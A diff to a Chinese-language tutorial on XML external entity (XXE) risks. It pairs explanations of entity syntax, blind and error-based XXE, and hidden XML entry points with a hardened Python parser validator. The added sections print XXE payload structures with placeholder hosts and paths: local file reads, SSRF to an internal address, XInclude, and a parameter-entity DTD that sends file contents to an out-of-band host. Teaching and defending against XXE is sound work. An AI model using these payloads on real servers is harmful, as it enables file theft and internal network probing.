@@ -56,6 +56,45 @@
 
 XML 外部实体风险（XXE）的根源在于 **XML 1.0 规范设计了强大的 DTD 与外部实体加载能力，而部分历史或未加固的解析器默认保留了这些特性**。业务代码通常只想读取 `<productId>` 等纯数据节点；但若解析器启用了外部实体解析，反序列化阶段就会意外获得文件 I/O 与网络 I/O 能力，违背最小权限原则。
 
+### 1.1 XML 实体语法拆解：内部实体、外部实体与参数实体
+
+要在网络抓包（Burp Suite / DevTools）或安全审计日志中准确识别异常 XML 报文，必须先分清 XML 规范里的三类实体声明语法：
+
+1. **内部实体（Internal Entity）**：在文档头部 `<!DOCTYPE ... [ ... ]>` 内部 DTD 子集中定义的常量宏，解析时原地替换为固定文本，本身不产生外部 I/O：
+
+   ```xml
+   <?xml version="1.0" encoding="UTF-8"?>
+   <!DOCTYPE stockCheck [
+     <!ENTITY brandName "DemoStore">
+   ]>
+   <stockCheck><productId>381</productId><note>&brandName;</note></stockCheck>
+   ```
+
+   正文中通过 `&实体名;` 引用，解析器展开后 `<note>` 的文本即为 `DemoStore`。
+
+2. **外部实体（External Entity，`SYSTEM` 关键字）**：在声明中使用 `SYSTEM`（或 `PUBLIC`）关键字并附加 URI 时，实体不再是静态文本，而是指示解析器在构建文档树阶段按该 URI 从外部读取数据：
+
+   ```xml
+   <?xml version="1.0" encoding="UTF-8"?>
+   <!DOCTYPE stockCheck [
+     <!ENTITY extResource SYSTEM "uri-scheme://resource-location">
+   ]>
+   <stockCheck><productId>&extResource;</productId><storeId>1</storeId></stockCheck>
+   ```
+
+   一旦未加固的解析器展开 `&extResource;`，底层库会依据 URI 协议（如 `file://`、`http://` 等）发起文件读取或网络请求，并将取回的内容直接填入 `<productId>` 节点。
+
+3. **参数实体（Parameter Entity，`%` 语法）**：普通实体（`&entity;`）只能在 XML 文档正文的元素或属性值中引用，**不能用于 DTD 声明块内部**；而带 `%` 标记的参数实体专用于在 DTD 内部复用规则或引入外部 `.dtd` 文件：
+
+   ```xml
+   <!DOCTYPE stockCheck [
+     <!ENTITY % extDtd SYSTEM "http://dtd-server.example.invalid/schema.dtd">
+     %extDtd;
+   ]>
+   ```
+
+   声明时在实体名之前加上 `%`（`<!ENTITY % 名称 ...>`），并在 DTD 内部使用 `%名称;` 展开。正因为参数实体可在 DTD 解析期执行外联与二次声明，它是理解盲型 XXE 与报错型解析交互的关键语法基础。
+
 ```mermaid
 flowchart TD
     R["客户端提交 XML 报文或 XML 容器文件"] --> P{"服务端 XML 解析器安全配置"}
@@ -73,22 +112,105 @@ flowchart TD
 
 ## 二、服务端 XML 解析的典型风险维度与隐藏入口
 
-### 2.1 四类典型安全影响模型
+对照 PortSwigger 官网专题的核心脉络，下面从**四类典型安全影响模型**与**三类隐藏解析入口**分别拆解报文特征与底层解析机理。
 
-1. **本地文件系统边界暴露**：当解析器支持本地文件 URI 且解析后的字段被回显在响应中时，服务端进程可读的配置文件或元数据面临外泄风险。
-2. **引发服务端请求伪造（SSRF）**：当解析器支持网络协议 URI 时，解析阶段本身即会触发服务端主动发起内部或外部连接，直接与第 19 课的 SSRF 风险耦合。
-3. **盲型 XXE 与带外交互**：即使应用不回显解析值，未加固解析器仍可能在处理参数实体与外部 DTD 时发起后台出站连接。
-4. **解析器异常信息泄露**：若服务端缺少统一异常兜底、将底层解析器详尽报错堆栈直接返回客户端，错误文本本身也可能暴露敏感上下文。
+### 2.1 四类典型安全影响模型与报文特征
 
-### 2.2 三类容易被忽视的隐藏处理入口
+1. **本地文件系统边界暴露（Retrieving Files via XXE）**：当 XML 解析器允许 `file://` 本地文件 URI，且业务接口将某个 XML 节点的解析结果（如报错提示或查询结果里的商品编号）回显在 HTTP 响应中时，包含本地文件 URI 的外部实体声明便会突破应用数据边界。典型识别特征是在 `<!DOCTYPE>` 中出现 `SYSTEM "file://..."` 并在业务节点中通过 `&实体名;` 引用：
 
-即便对外接口主打 JSON，XML 解析器仍常通过以下隐藏入口被触发：
+   ```xml
+   <!-- 仅用于日志识别与防御原理分析的结构示意（占位路径） -->
+   <!DOCTYPE stockCheck [
+     <!ENTITY localDoc SYSTEM "file:///path/to/demo-config.txt">
+   ]>
+   <stockCheck><productId>&localDoc;</productId><storeId>1</storeId></stockCheck>
+   ```
+
+   若解析器未禁用外部实体，反序列化阶段就会以服务端进程权限读取该路径内容，并替换进 `<productId>` 文本节点。
+
+2. **引发服务端请求伪造（Performing SSRF via XXE）**：当外部实体声明中的 `SYSTEM` URI 使用 `http://` 或 `https://` 等网络协议时，XML 解析阶段本身就会驱使后端服务器向内网主机、本机环回接口或云实例元数据服务发起主动连接（与第 19 课 SSRF 风险直接耦合）：
+
+   ```xml
+   <!-- 仅用于协议特征识别的占位示意（使用 RFC 5737 文档保留地址） -->
+   <!DOCTYPE stockCheck [
+     <!ENTITY internalSvc SYSTEM "http://192.0.2.10:8080/internal/status">
+   ]>
+   <stockCheck><productId>&internalSvc;</productId><storeId>1</storeId></stockCheck>
+   ```
+
+   若响应内容被回显，属于有回显 SSRF；即便节点内容不回显，解析阶段仍可能触发内部状态变化或盲型网络探测。
+
+3. **盲型 XXE 与参数实体/外部 DTD 交互机理（Blind XXE）**：实际业务中许多接口不会把解析后的 XML 节点文本直接回显给客户端。在这种**盲型（Blind）**场景下，未加固的解析器依然存在两类高危交互路径：
+   - **带外网络交互探测（Out-of-Band Detection）**：即使普通外部实体未被回显或被业务层拦截，DTD 阶段声明并展开参数实体（`<!ENTITY % probe SYSTEM "http://telemetry.example.invalid/"> %probe;`）仍会令解析器主动发起 DNS 查询与 HTTP 出站请求。在授权安全审计中，安全人员常借助服务端出站日志或带外遥测平台确认解析器是否对外发起了解析连接。
+   - **为何盲型数据外带与报错型泄露常依赖“参数实体 + 外部 DTD”**：XML 1.0 规范明确禁止在文档自带的**内部 DTD 子集**中把一个参数实体嵌套引用在另一个实体声明的值里；但规范允许在**外部托管的 `.dtd` 文件**中进行此类嵌套组合。因此，当未加固解析器加载外部 DTD（`%extDtd;`）时，外部 DTD 内部可以先后定义多个参数实体，将第一段读取到的数据动态拼入第二个外部 URI（触发带外请求）或故意拼入一个不存在的路径以触发包含该片段的底层解析错误（**Error-Based XXE**）。下面用无害的伪结构展示该两阶段解析顺序：
+
+     ```xml
+     <!-- 阶段 1：主 XML 仅引用外部 DTD 参数实体（占位域名） -->
+     <!DOCTYPE stockCheck [
+       <!ENTITY % extDtd SYSTEM "http://dtd-host.example.invalid/rules.dtd">
+       %extDtd;
+     ]>
+     <stockCheck><productId>381</productId><storeId>1</storeId></stockCheck>
+     ```
+
+     ```xml
+     <!-- 阶段 2：外部 DTD 内部组合参数实体，动态声明第二层实体（原理解析示意） -->
+     <!ENTITY % resource SYSTEM "file:///path/to/demo-file.txt">
+     <!ENTITY % wrapper "<!ENTITY &#x25; trigger SYSTEM 'http://oob.example.invalid/?meta=%resource;'>">
+     %wrapper;
+     %trigger;
+     ```
+
+     此外，即便服务器在网络层阻断了全部外部出站流量，若宿主机本地存在已知路径的系统级 `.dtd` 文件，未禁用 DTD 的解析器在特定条件下仍可能通过引用本地 DTD 并重定义其内部已有参数实体，诱发携带局部文本的解析器异常。
+
+4. **解析器异常泄露与实体膨胀拒绝服务**：除上述报错型 XXE 外，即使不涉及任何外部 URI，嵌套多层内部实体（经典的 **Billion Laughs / XML 炸弹**）也能令几百字节的输入在内存中指数级展开至数 GB，直接耗尽服务端 CPU 与内存；若服务未对解析异常做统一脱敏，底层解析栈信息还会直接暴露路径与组件版本。
+
+### 2.2 三类容易被忽视的隐藏处理入口（Finding Hidden Attack Surface）
+
+即便对外接口主打 JSON 或普通表单，XML 解析器仍常通过以下三类隐藏入口被触发：
 
 | 隐藏入口 / 场景 | 解析器底层成因 | 工程加固要点 |
 | :--- | :--- | :--- |
-| **XInclude 文档嵌套** | 后端把用户输入拼入服务端 XML 模板时，启用了 XInclude 的解析器会解析子元素中的外部引用 | 显式关闭解析器 XInclude 特性，并对嵌入 XML 的动态文本做严格转义 |
-| **XML 格式文件上传** | SVG 为纯 XML 文本，DOCX/XLSX/PPTX 为内含多个 XML 的 ZIP 容器，转码或提取库会调用 XML 解析器 | 将所有图片/文档处理库纳入加固范围，限制上传格式并在沙箱中解析 |
-| **Content-Type 媒体类型切换** | Web 框架同时注册了 JSON 与 XML 绑定器，切换请求头媒体类型即可路由至 XML 解析器 | 在路由与中间件显式限定允许的 `Content-Type` 白名单，禁用冗余 XML 转换器 |
+| **XInclude 文档嵌套** | 后端把用户输入拼入服务端 XML 模板时，无法插入顶层 `<!DOCTYPE>`，但启用了 XInclude 的解析器会解析普通子元素内的外部引用 | 显式关闭解析器 XInclude 特性，并对嵌入 XML 的动态文本做严格转义 |
+| **XML 格式文件上传** | SVG 为纯 XML 文本，DOCX/XLSX/PPTX 为内含多个 XML（如 `word/document.xml`）的 ZIP 容器，转码或内容提取库会调用 XML 解析器 | 将所有图片/文档处理库纳入加固范围，限制上传格式并在隔离沙箱中解析 |
+| **Content-Type 媒体类型切换** | Web 框架同时注册了 JSON、表单与 XML 绑定器，修改请求头媒体类型即可将同一端点路由至 XML 解析器 | 在路由与中间件显式限定允许的 `Content-Type` 白名单，禁用冗余 XML 转换器 |
+
+在抓包和白盒代码审计中，可以重点留意以下三种典型结构特征：
+
+1. **XInclude 片段特征**（无需顶层 `<!DOCTYPE>`，仅需在普通节点内声明 `http://www.w3.org/2001/XInclude` 命名空间）：
+
+   ```xml
+   <productId xmlns:xi="http://www.w3.org/2001/XInclude">
+     <xi:include parse="text" href="file:///path/to/demo-config.txt"/>
+   </productId>
+   ```
+
+2. **SVG 矢量图文件本质为 XML 文档**（上传 `.svg` 头像或图标后，若服务端图形渲染库未禁用外部实体，文档顶部的 DTD/实体或文本节点会在光栅化渲染阶段被解析）：
+
+   ```xml
+   <?xml version="1.0" encoding="UTF-8"?>
+   <svg xmlns="http://www.w3.org/2000/svg" width="128" height="128">
+     <text x="10" y="32">Demo SVG Label</text>
+   </svg>
+   ```
+
+3. **HTTP `Content-Type` 协商切换特征**（原本接收普通表单的端点，在框架未禁用 XML 反序列化器时可能接受 `text/xml` 或 `application/xml`）：
+
+   ```http
+   # 常规客户端表单提交
+   POST /api/check HTTP/1.1
+   Host: shop.example.com
+   Content-Type: application/x-www-form-urlencoded
+
+   productId=381&storeId=1
+
+   # 同一端点在未收敛 Content-Type 白名单时可能被路由至 XML 解析器
+   POST /api/check HTTP/1.1
+   Host: shop.example.com
+   Content-Type: text/xml
+
+   <?xml version="1.0" encoding="UTF-8"?><stockCheck><productId>381</productId><storeId>1</storeId></stockCheck>
+   ```
 
 > [!WARNING]
 > **常见避坑指南**：切勿用正则或关键字黑名单扫描原始请求体来防范 XXE——编码变体、XInclude 命名空间以及 ZIP 封装的 DOCX/XLSX 二进制流均会令表层字符串过滤失效。唯一可靠的根治手段是在 **XML 解析器配置层** 彻底禁用 DTD、外部实体与 XInclude。
@@ -97,7 +219,7 @@ flowchart TD
 
 ## 三、本地可复现实验：安全 XML 解析校验器与多语言加固配置
 
-下面通过仅依赖 Python 3 标准库的示例（`safe_xml_parser_demo.py`），演示两阶段防御解析管线：先以 `xml.parsers.expat` 事件流预检并阻断 `DOCTYPE`、实体声明与 XInclude 命名空间，再通过 `ElementTree` 执行严格的业务字段类型校验。
+下面通过仅依赖 Python 3 标准库的示例（`safe_xml_parser_demo.py`），演示两阶段纵深防御解析管线：第一阶段以 `xml.parsers.expat` 事件流预检并阻断 `DOCTYPE`、实体声明（`on_entity_decl`）、外部 DTD/实体引用（`on_external_entity_ref`）与 XInclude 命名空间；第二阶段通过 `ElementTree` 执行严格的子元素白名单与业务字段类型校验。同时，示例还会对比演示：默认严格模式在首层即拦截 `DOCTYPE`，即便个别遗留兼容场景必须放行基础 `DOCTYPE` 头，底层的实体声明与外部引用回调仍会构成纵深防线。
 
 ```python
 from dataclasses import dataclass
@@ -107,6 +229,7 @@ from xml.parsers import expat
 
 # 禁止出现的危险命名空间（例如 XInclude）
 FORBIDDEN_NAMESPACES = {"http://www.w3.org/2001/XInclude"}
+ALLOWED_CHILD_TAGS = {"productId", "storeId"}
 MAX_XML_BYTES = 8192  # 限制最大报文体积，防止异常嵌套或超大文档消耗资源
 
 
@@ -120,21 +243,32 @@ class StockCheckRequest:
     store_id: int
 
 
-def enforce_xml_security_policy(xml_bytes: bytes) -> None:
+def enforce_xml_security_policy(
+    xml_bytes: bytes,
+    *,
+    allow_legacy_doctype: bool = False,
+) -> None:
     """第一阶段：使用 Expat 事件流预检，显式禁用 DOCTYPE、自定义实体与 XInclude"""
     if len(xml_bytes) > MAX_XML_BYTES:
         raise UnsafeXMLFeatureError(f"文档体积超过上限 {MAX_XML_BYTES} 字节")
 
     parser = expat.ParserCreate(namespace_separator=" ")
+    # 启用参数实体/外部 DTD 回调通知（回调内直接抛错中止，绝不发起任何外部加载）
+    parser.SetParamEntityParsing(expat.XML_PARAM_ENTITY_PARSING_ALWAYS)
 
     def on_doctype(*_args) -> None:
-        raise UnsafeXMLFeatureError("安全策略拦截：禁止任何 DOCTYPE / DTD 声明")
+        if not allow_legacy_doctype:
+            raise UnsafeXMLFeatureError("安全策略拦截：禁止任何 DOCTYPE / DTD 声明")
 
-    def on_entity_decl(*_args) -> None:
-        raise UnsafeXMLFeatureError("安全策略拦截：禁止任何 XML 实体声明")
+    def on_entity_decl(entity_name: str, *_args) -> None:
+        raise UnsafeXMLFeatureError(
+            f"安全策略拦截：禁止任何 XML 实体声明（实体名: '{entity_name}'）"
+        )
 
-    def on_external_entity_ref(*_args) -> int:
-        raise UnsafeXMLFeatureError("安全策略拦截：禁止解析外部实体引用")
+    def on_external_entity_ref(_context, _base, system_id, _public_id) -> int:
+        raise UnsafeXMLFeatureError(
+            f"安全策略拦截：禁止解析外部实体或外部 DTD 引用（URI: '{system_id}'）"
+        )
 
     def on_start_namespace(prefix: str, uri: str) -> None:
         if uri in FORBIDDEN_NAMESPACES:
@@ -155,25 +289,43 @@ def enforce_xml_security_policy(xml_bytes: bytes) -> None:
         raise UnsafeXMLFeatureError("XML 语法格式无效，解析已中止") from exc
 
 
-def parse_stock_check_secure(raw_xml: str) -> Tuple[bool, str]:
+def parse_stock_check_secure(
+    raw_xml: str,
+    *,
+    allow_legacy_doctype: bool = False,
+) -> Tuple[bool, str]:
     """第二阶段：通过安全预检后，再按严格白名单结构解析业务字段"""
     xml_bytes = raw_xml.encode("utf-8")
     try:
-        enforce_xml_security_policy(xml_bytes)
+        enforce_xml_security_policy(
+            xml_bytes, allow_legacy_doctype=allow_legacy_doctype
+        )
         root = ET.fromstring(xml_bytes)
     except UnsafeXMLFeatureError as exc:
         return False, f"400 Bad Request: {exc}"
     except ET.ParseError:
         return False, "400 Bad Request: XML 结构校验失败"
 
-    # 严格校验根节点与业务字段类型，拒绝未声明元素
+    # 严格校验根节点与业务字段白名单，拒绝任何未声明或重复子元素
     if root.tag != "stockCheck":
         return False, f"400 Bad Request: 非预期的根节点 <{root.tag}>"
 
+    child_tags = [child.tag for child in root]
+    if len(root) != len(ALLOWED_CHILD_TAGS) or set(child_tags) != ALLOWED_CHILD_TAGS:
+        return (
+            False,
+            f"400 Bad Request: 子元素不合规（仅允许 {sorted(ALLOWED_CHILD_TAGS)} 各一个，实际收到 {child_tags}）",
+        )
+
     product_node = root.find("productId")
     store_node = root.find("storeId")
-    if product_node is None or store_node is None:
-        return False, "400 Bad Request: 缺少必需字段 productId 或 storeId"
+    if (
+        product_node is None
+        or store_node is None
+        or len(product_node) > 0
+        or len(store_node) > 0
+    ):
+        return False, "400 Bad Request: productId 与 storeId 必须为纯文本叶子节点"
 
     try:
         req = StockCheckRequest(
@@ -198,28 +350,54 @@ if __name__ == "__main__":
     print("[案例1-合法业务报文]")
     print(" ", parse_stock_check_secure(valid_xml)[1])
 
-    # 案例 2：包含普通结构 DTD 声明的报文（验证禁用 DOCTYPE 策略生效）
+    # 案例 2：包含 DOCTYPE 声明的报文（默认严格模式下由 on_doctype 第一道防线拦截）
     doctype_xml = (
         '<?xml version="1.0" encoding="UTF-8"?>'
         "<!DOCTYPE stockCheck [ <!ELEMENT stockCheck (#PCDATA)> ]>"
         "<stockCheck>demo</stockCheck>"
     )
-    print("[案例2-包含 DOCTYPE 声明]")
+    print("[案例2-包含 DOCTYPE 声明（严格模式）]")
     print(" ", parse_stock_check_secure(doctype_xml)[1])
 
-    # 案例 3：包含 XInclude 命名空间声明的报文（验证命名空间阻断策略生效）
+    # 案例 3：遗留兼容模式下允许基础 DOCTYPE 时，实体声明仍会被 on_entity_decl 纵深防线拦截
+    entity_decl_xml = (
+        '<?xml version="1.0" encoding="UTF-8"?>'
+        '<!DOCTYPE stockCheck [ <!ENTITY demoExt SYSTEM "http://example.invalid/resource"> ]>'
+        "<stockCheck><productId>&demoExt;</productId><storeId>1</storeId></stockCheck>"
+    )
+    print("[案例3-包含外部实体声明（触发 on_entity_decl 纵深拦截）]")
+    print(" ", parse_stock_check_secure(entity_decl_xml, allow_legacy_doctype=True)[1])
+
+    # 案例 4：遗留兼容模式下外部 DTD 引用被 on_external_entity_ref 纵深防线拦截
+    ext_dtd_xml = (
+        '<?xml version="1.0" encoding="UTF-8"?>'
+        '<!DOCTYPE stockCheck SYSTEM "http://example.invalid/schema.dtd">'
+        "<stockCheck><productId>381</productId><storeId>1</storeId></stockCheck>"
+    )
+    print("[案例4-引用外部 DTD（触发 on_external_entity_ref 纵深拦截）]")
+    print(" ", parse_stock_check_secure(ext_dtd_xml, allow_legacy_doctype=True)[1])
+
+    # 案例 5：包含 XInclude 命名空间声明的报文（验证命名空间阻断策略生效）
     xinclude_xml = (
         '<stockCheck xmlns:xi="http://www.w3.org/2001/XInclude">'
         "<productId>381</productId><storeId>1</storeId></stockCheck>"
     )
-    print("[案例3-包含受限命名空间]")
+    print("[案例5-包含受限命名空间]")
     print(" ", parse_stock_check_secure(xinclude_xml)[1])
 
-    # 案例 4：字段类型不合规的报文（验证业务 Schema 严格校验生效）
+    # 案例 6：包含多余未声明子元素的报文（验证子节点白名单校验生效）
+    extra_elem_xml = (
+        "<stockCheck><productId>381</productId><storeId>1</storeId>"
+        "<extra>unexpected</extra></stockCheck>"
+    )
+    print("[案例6-包含未声明多余子元素]")
+    print(" ", parse_stock_check_secure(extra_elem_xml)[1])
+
+    # 案例 7：字段类型不合规的报文（验证业务 Schema 严格校验生效）
     invalid_schema_xml = (
         "<stockCheck><productId>abc</productId><storeId>1</storeId></stockCheck>"
     )
-    print("[案例4-非法字段类型]")
+    print("[案例7-非法字段类型]")
     print(" ", parse_stock_check_secure(invalid_schema_xml)[1])
 ```
 
@@ -228,11 +406,17 @@ if __name__ == "__main__":
 ```text
 [案例1-合法业务报文]
   200 OK: 安全解析通过 -> productId=381, storeId=1
-[案例2-包含 DOCTYPE 声明]
+[案例2-包含 DOCTYPE 声明（严格模式）]
   400 Bad Request: 安全策略拦截：禁止任何 DOCTYPE / DTD 声明
-[案例3-包含受限命名空间]
+[案例3-包含外部实体声明（触发 on_entity_decl 纵深拦截）]
+  400 Bad Request: 安全策略拦截：禁止任何 XML 实体声明（实体名: 'demoExt'）
+[案例4-引用外部 DTD（触发 on_external_entity_ref 纵深拦截）]
+  400 Bad Request: 安全策略拦截：禁止解析外部实体或外部 DTD 引用（URI: 'http://example.invalid/schema.dtd'）
+[案例5-包含受限命名空间]
   400 Bad Request: 安全策略拦截：禁止使用受限命名空间 'http://www.w3.org/2001/XInclude' (前缀: xi)
-[案例4-非法字段类型]
+[案例6-包含未声明多余子元素]
+  400 Bad Request: 子元素不合规（仅允许 ['productId', 'storeId'] 各一个，实际收到 ['productId', 'storeId', 'extra']）
+[案例7-非法字段类型]
   400 Bad Request: productId 与 storeId 必须为合法整数
 ```
 
